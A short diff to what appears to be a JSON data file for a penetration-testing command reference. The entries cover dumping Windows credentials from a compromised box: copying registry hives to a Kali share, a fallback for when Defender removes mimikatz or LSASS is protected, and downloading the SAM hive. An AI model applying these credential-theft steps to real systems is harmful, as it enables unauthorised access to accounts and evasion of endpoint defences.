@@ -20408,7 +20408,9 @@
     "explanation": "On the box: mount the Kali share and copy the hives. && so each step fails fast - stops at the first copy that can't reach the share",
     "section": "DUMP",
     "route": "A shell on the box",
-    "shell": "cmd"
+    "shell": "cmd",
+    "fallback": true,
+    "useWhen": "mimikatz didn't write mk.txt (Defender ate it or LSASS is protected) - the reg-save path fell back to just now"
    },
    {
     "cmd": "download C:/Users/<USER>/AppData/Local/Temp/sam",
